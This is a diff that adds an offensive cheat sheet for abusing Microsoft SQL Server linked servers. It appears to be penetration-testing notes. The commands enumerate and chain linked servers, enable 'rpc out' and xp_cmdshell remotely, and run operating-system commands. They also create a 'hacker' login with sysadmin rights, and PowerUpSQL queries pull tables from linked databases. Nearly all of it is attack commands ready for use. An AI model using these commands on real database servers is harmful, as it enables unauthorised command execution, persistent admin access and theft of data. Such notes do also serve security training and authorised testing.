@@ -1,0 +1,29 @@
+select * from master..sysservers
+-- execute query through the link
+select * from openquery("dcorp-sql1", 'select * from master..sysservers')
+select version from openquery("linkedserver", 'select @@version as version');
+-- chain multiple openquery
+select version from openquery("link1",'select version from openquery("link2","select @@version as version")')
+-- enable rpc out for xp_cmdshell
+EXEC sp_serveroption 'sqllinked-hostname', 'rpc', 'true';
+EXEC sp_serveroption 'sqllinked-hostname', 'rpc out', 'true';
+select * from openquery("SQL03", 'EXEC sp_serveroption ''SQL03'',''rpc'',''true'';');
+select * from openquery("SQL03", 'EXEC sp_serveroption ''SQL03'',''rpc out'',''true'';');
+-- execute shell commands
+EXECUTE('sp_configure ''xp_cmdshell'',1;reconfigure;') AT LinkedServer
+select 1 from openquery("linkedserver",'select 1;exec master..xp_cmdshell "dir c:"')
+-- create user and give admin privileges
+EXECUTE('EXECUTE(''CREATE LOGIN hacker WITH PASSWORD = ''''P@ssword123.'''' '') AT "DOMINIO\SERVER1"') AT "DOMINIO\SERVER2"
+EXECUTE('EXECUTE(''sp_addsrvrolemember ''''hacker'''' , ''''sysadmin'''' '') AT "DOMINIO\SERVER1"') AT "DOMINIO\SERVER2"
+Get-SQLInstanceDomain | Get-SQLServerLink -Verbose
+Get-SQLServerLinkCrawl -Instance "<DBSERVERNAME\DBInstance>" -Verbose
+select * from openquery("<instance>",'select * from openquery("<instance2>",''select * from master..sysservers'')')
+Get-SQLQuery -Instance "<DBSERVERNAME\DBInstance>" -Query "select * from openquery(`"<DBSERVERNAME\DBInstance>`",'select @@version')" -Verbose
+SQL> EXECUTE('EXEC sp_configure ''show advanced options'',1') at "linked.database.local";
+SQL> EXECUTE('RECONFIGURE') at "linked.database.local";
+SQL> EXECUTE('EXEC sp_configure ''xp_cmdshell'',1;') at "linked.database.local";
+SQL> EXECUTE('exec xp_cmdshell whoami') at "linked.database.local";
+Get-SQLQuery -Instance "<DBSERVERNAME\DBInstance>" -Query "select * from openquery(`"<DatabaseLinkName>`",'select name from sys.databases')" -Verbose
+Get-SQLQuery -Instance "<DBSERVERNAME\DBInstance>" -Query "select * from openquery(`"<DatabaseLinkName>`",'select name from <DatabaseNameFromPreviousCommand>.sys.tables')" -Verbose
+Get-SQLQuery -Instance "<DBSERVERNAME\DBInstance>" -Query "select * from openquery(`"<DatabaseLinkName>`",'select TOP 5 * from <DatabaseNameFromPreviousCommand>.dbo.<TableNameFromPreviousCommand>')" -Verbose
+Get-SQLQuery -Instance "<DBSERVERNAME\DBInstance>" -Query "select * from openquery(`"<DatabaseLinkName>`"'select * from <DatabaseNameFromPreviousCommand>.dbo.<TableNameFromPreviousCommand> where <ColumnNameFromPreviousCommand>=<ColumnValueFromPreviousCommand>')" -Verbose
